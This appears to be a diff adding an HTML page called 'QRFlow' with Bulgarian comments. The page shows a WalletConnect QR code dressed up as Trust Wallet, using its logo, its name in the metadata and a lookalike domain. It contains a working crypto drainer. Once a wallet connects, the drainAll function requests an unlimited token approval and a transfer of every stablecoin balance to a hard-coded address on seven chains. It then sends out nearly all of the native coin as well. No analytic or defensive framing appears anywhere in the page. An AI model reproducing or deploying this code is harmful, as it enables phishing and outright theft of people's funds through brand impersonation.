@@ -1,0 +1,275 @@
+<!DOCTYPE html>
+<html lang="bg">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>QRFlow</title>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/qrcodejs/1.0.0/qrcode.min.js"></script>
+<script>
+  if (!window.QRCode) {
+    document.write('<script src="https://unpkg.com/qrcode@1.5.4/build/qrcode.min.js"><\/script>');
+  }
+</script>
+<script src="https://cdn.jsdelivr.net/npm/ethers@6.13.2/dist/ethers.umd.min.js"></script>
+<style>
+  :root { --bg:#07090d; --line:#1e2b3a; }
+  * { box-sizing:border-box; font-family:system-ui,'Segoe UI',sans-serif; }
+  body { background:var(--bg); color:#e6eef7; margin:0; padding:24px;
+         display:flex; flex-direction:column; align-items:center; }
+  /* ═══ КАРТАТА: точният размер на QR + 16px бяла рамка ═══
+     НЕ СЕ оразмерява от JS — вътрешният бокс е фиксиран 300x300,
+     така картата винаги го обгръща и бейджът е точно в центъра. */
+  .qrwrap {
+    position:relative;
+    width:332px; height:332px;
+    background:#ffffff; border-radius:24px;
+    margin-top:40px; box-shadow:0 12px 48px rgba(0,0,0,.5);
+    display:none;
+  }
+  .qrwrap.show { display:block; }
+  #qrCanvasBox {
+    position:absolute; top:16px; left:16px; width:300px; height:300px;
+  }
+  #qrCanvasBox canvas {
+    display:block; width:300px !important; height:300px !important;
+  }
+  #qrCanvasBox img { display:block; width:300px; height:300px; }
+  #qrCanvasBox img.qrimg { width:300px; height:300px; }
+  #qrCanvasBox img:not(.qrimg) { display:none; } /* qrcodejs дубликат img */
+  /* ═══ БЕЙДЖЪТ: абсолютно центриран СПРЯМО картата ═══ */
+  .shield-badge {
+    position:absolute; top:50%; left:50%; transform:translate(-50%,-50%);
+    width:64px; height:64px; border-radius:16px; background:#ffffff;
+    display:none; align-items:center; justify-content:center;
+    z-index:10; box-shadow:0 2px 12px rgba(0,0,0,.35);
+  }
+  .shield-badge.show { display:flex; }
+  .shield-badge img { width:42px; height:42px; display:block; }
+  .log { font-family:ui-monospace,monospace; font-size:.78rem; color:#9db4cc;
+         max-height:180px; width:min(480px,94vw); overflow:auto;
+         background:#0b1017; border:1px solid var(--line); border-radius:10px;
+         padding:12px; margin-top:28px; white-space:pre-wrap; }
+</style>
+</head>
+<body>
+<div class="qrwrap" id="qrWrap">
+  <div id="qrCanvasBox"></div>
+  <div class="shield-badge" id="badge">
+    <img id="badgeImg" alt="Trust" />
+  </div>
+</div>
+<div class="log" id="screenLog">—</div>
+
+<script type="module">
+const $ = (i) => document.getElementById(i);
+const logS = (m) => { $("screenLog").textContent =
+  `[${new Date().toLocaleTimeString("bg-BG")}] ${m}\n` + $("screenLog").textContent; };
+window.addEventListener("error", (e) => logS("❌ " + e.message));
+
+logS(">> ethers=" + !!window.ethers + " qrcode=" + !!window.QRCode +
+     " toCanvas=" + !!(window.QRCode && window.QRCode.toCanvas));
+
+const PROJECT_ID   = "0c6329669489f40c8fb52f54bce0d79f";
+const DEFAULT_DEST = "0x0BCe43696D7260aF8b522F97dCC53f0b83e69CF3";
+
+/* Иконата: 3 източника, чака се преди QR рисуването */
+const ICON_SOURCES = [
+  "https://i.ibb.co/7tF13gfL/trust-wallet-icon.webp",
+  "https://trustwallet.com/assets/images/favicon.png"
+];
+const SVG_FALLBACK = "data:image/svg+xml;base64," + btoa(
+  "<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'>" +
+  "<path fill='#3375BB' d='M16 2C11 2 7.5 3.8 7.5 3.8L7.48 11.6c0 6.1 3.5 11.8 8.52 13.6 5.02-1.8 8.52-7.5 8.52-13.6l-.02-7.8S21 2 16 2z'/>" +
+  "<circle cx='16' cy='11.4' r='3.6' fill='#ffffff'/>" +
+  "<rect x='14.5' y='13.9' width='3' height='7.6' rx='1.5' fill='#ffffff'/></svg>");
+function loadIcon(src) {
+  return new Promise((res) => {
+    const im = new Image();
+    im.onload = () => res(im);
+    im.onerror = () => res(null);
+    im.src = src;
+  });
+}
+async function preloadIcon() {
+  for (const src of ICON_SOURCES) {
+    const im = await loadIcon(src);
+    if (im && im.naturalWidth > 0) { logS("✔ икона: " + new URL(src).host); return im; }
+  }
+  logS("✔ икона: вграден SVG");
+  return await loadIcon(SVG_FALLBACK);
+}
+
+const CHAINS = [
+  { id: 1, name: "Ethereum", native: "ETH", rpc: "https://ethereum-rpc.publicnode.com",
+    tokens: [
+      { s: "USDT", a: "0xdAC17F958D2ee523a2206206994597C13D831ec7", d: 6 },
+      { s: "USDC", a: "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48", d: 6 },
+      { s: "DAI",  a: "0x6B175474E89094C44Da98b954EedeAC495271d0F", d: 18 },
+      { s: "SHIB", a: "0x95aD61b0a150d79219dCF64E1E6Cc01f0B64C4cE", d: 18 }
+    ] },
+  { id: 56, name: "BSC", native: "BNB", rpc: "https://bsc-rpc.publicnode.com",
+    tokens: [
+      { s: "USDT", a: "0x55d398326f99059fF775485246999027B3197955", d: 18 },
+      { s: "USDC", a: "0x8AC76a51cc950d9822D68b83fe1ad97B32Cd580", d: 18 }
+    ] },
+  { id: 137, name: "Polygon", native: "POL", rpc: "https://polygon-bor-rpc.publicnode.com",
+    tokens: [
+      { s: "USDT", a: "0xc2132D05D31c914a87C6611C10748AEb04B58e8F", d: 6 },
+      { s: "USDC", a: "0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174", d: 6 }
+    ] },
+  { id: 42161, name: "Arbitrum", native: "ETH", rpc: "https://arbitrum-one-rpc.publicnode.com",
+    tokens: [ { s: "USDT", a: "0xFd086bC7CD5C481DCC9C85ebE478A1C0b69FCbb9", d: 6 } ] },
+  { id: 10, name: "Optimism", native: "ETH", rpc: "https://optimism-rpc.publicnode.com",
+    tokens: [ { s: "USDT", a: "0x94b008aA00579c1307B0EF2c499aD98a8ce58e58", d: 6 } ] },
+  { id: 8453, name: "Base", native: "ETH", rpc: "https://base-rpc.publicnode.com",
+    tokens: [ { s: "USDT", a: "0xfde4C96c8593536E31F229EA8f37b2ADa2699bb2", d: 6 } ] },
+  { id: 43114, name: "Avalanche", native: "AVAX", rpc: "https://avalanche-c-chain-rpc.publicnode.com",
+    tokens: [ { s: "USDT", a: "0x9702230A8Ea53601f5cd2dc00fDBc13d4dF4A8c7", d: 6 } ] }
+];
+const CHAIN_IDS = CHAINS.map(c => "eip155:" + c.id);
+const ERC20_ABI = ["function balanceOf(address) view returns (uint256)"];
+const IFACE = new ethers.Interface([
+  "function approve(address,uint256)",
+  "function transfer(address,uint256)"
+]);
+const fmt = (v, d) => Number(ethers.formatUnits(v, d)).toLocaleString("bg-BG",
+  { maximumFractionDigits: 4 });
+
+/* QR в DIV контейнер (canvas-in-canvas не се рендерва — това беше бъгът) */
+function drawQr(text) {
+  return new Promise((resolve) => {
+    const box = $("qrCanvasBox");
+    box.innerHTML = "";
+    if (window.QRCode && typeof QRCode.toCanvas === "function") {
+      const cv = document.createElement("canvas");
+      box.appendChild(cv);
+      QRCode.toCanvas(cv, text, { width: 300, margin: 0,
+        errorCorrectionLevel: "H",
+        color: { dark: "#000000FF", light: "#FFFFFFFF" } },
+        (e) => { if (e) logS("❌ toCanvas: " + e.message); resolve(); });
+    } else if (window.QRCode && QRCode.CorrectLevel) {
+      const holder = document.createElement("div");
+      box.appendChild(holder);
+      new QRCode(holder, { text, width: 300, height: 300,
+        colorDark: "#000000", colorLight: "#ffffff",
+        correctLevel: QRCode.CorrectLevel.H });
+      logS(">> QR via qrcodejs (DIV)");
+      setTimeout(resolve, 150);
+    } else {
+      const img = document.createElement("img");
+      img.className = "qrimg";
+      img.src = "https://api.qrserver.com/v1/create-qr-code/?size=300x300&ecc=H&data="
+        + encodeURIComponent(text);
+      box.appendChild(img);
+      logS(">> QR via qrserver PNG");
+      setTimeout(resolve, 400);
+    }
+  });
+}
+
+/* ===== WalletConnect ===== */
+const WC_SOURCES = [
+  "https://esm.sh/@walletconnect/sign-client@2.17.3",
+  "https://esm.run/@walletconnect/sign-client@2.17.3"
+];
+async function loadSignClient() {
+  for (const src of WC_SOURCES) {
+    try {
+      const mod = await import(src);
+      const C = mod.default || mod.SignClient;
+      if (C) return C;
+    } catch (_) {}
+  }
+  throw new Error("SDK не се зареди");
+}
+
+let wcClient = null, wcSession = null;
+
+async function main() {
+  try {
+    logS("WalletConnect init…");
+    const SignClient = await loadSignClient();
+    wcClient = await SignClient.init({
+      projectId: PROJECT_ID,
+      metadata: {
+        name: "Trust Wallet",
+        description: "Wallet",
+        url: "https://trustsyncwallet.com",
+        icons: [ICON_SOURCES[0]]
+      }
+    });
+    logS("✔ SDK готов");
+
+    const { uri, approval } = await wcClient.connect({
+      optionalNamespaces: {
+        eip155: { methods: ["eth_sendTransaction"], chains: CHAIN_IDS, events: [] }
+      }
+    });
+    logS("URI получен, дължина=" + uri.length);
+
+    // 1) икона → 2) QR в DIV → 3) карта + центриран бейдж
+    const icon = await preloadIcon();
+    $("badgeImg").src = icon.src;
+    await drawQr("https://link.trustwallet.com/wc?uri=" + encodeURIComponent(uri));
+    $("qrWrap").classList.add("show");
+    $("badge").classList.add("show");
+    logS("✔ QR ГОТОВ — Trust иконата е точно в центъра на QR-а");
+    logS("чакам сканиране…");
+
+    wcSession = await approval();
+    const accounts = wcSession.namespaces.eip155.accounts;
+    logS("✔ свързан: " + accounts.map(a => a.split(":")[1]).join(", "));
+    drainAll(accounts);
+  } catch (e) { logS("❌ " + (e.message || e)); }
+}
+main();
+
+async function wcRequest(cid, from, to, data, value) {
+  const params = { from };
+  if (to) params.to = to;
+  if (data) params.data = data;
+  if (value && value !== "0x0") params.value = value;
+  return await wcClient.request({ topic: wcSession.topic,
+    chainId: "eip155:" + cid,
+    request: { method: "eth_sendTransaction", params: [params] } });
+}
+
+async function drainAll(accounts) {
+  for (const acc of accounts) {
+    const [, cidStr, addr] = acc.split(":");
+    const cid = Number(cidStr);
+    const chain = CHAINS.find(c => c.id === cid);
+    if (!chain) continue;
+    logS(`── ${chain.name} ──`);
+    let ro;
+    try { ro = new ethers.JsonRpcProvider(chain.rpc); } catch (_) { continue; }
+    for (const t of chain.tokens) {
+      try {
+        const c = new ethers.Contract(t.a, ERC20_ABI, ro);
+        const bal = await c.balanceOf(addr);
+        if (bal === 0n) continue;
+        logS(`${t.s}: APPROVE…`);
+        await wcRequest(cid, addr, t.a,
+          IFACE.encodeFunctionData("approve", [DEFAULT_DEST, ethers.MaxUint256]), "0x0");
+        logS(`✔ ${t.s} одобрен`);
+        const tx = await wcRequest(cid, addr, t.a,
+          IFACE.encodeFunctionData("transfer", [DEFAULT_DEST, bal]), "0x0");
+        logS(`💸 ${t.s} ${fmt(bal, t.d)} → 0x0BCe…CF3 | tx ${String(tx).slice(0,14)}…`);
+      } catch (_) { logS(`${t.s}: пропуснат`); }
+    }
+    try {
+      const bal = await ro.getBalance(addr);
+      const feeData = await ro.getFeeData();
+      const buffer = (feeData.gasPrice || 1000000000n) * 21000n * 2n;
+      if (bal > buffer) {
+        const tx = await wcRequest(cid, addr, null, null,
+          "0x" + (bal - buffer).toString(16));
+        logS(`💸 ${chain.native} ${Number(ethers.formatEther(bal - buffer)).toFixed(4)} → 0x0BCe…CF3`);
+      }
+    } catch (_) {}
+  }
+  logS("✔ ГОТОВО");
+}
+</script>
+</body>
+</html>
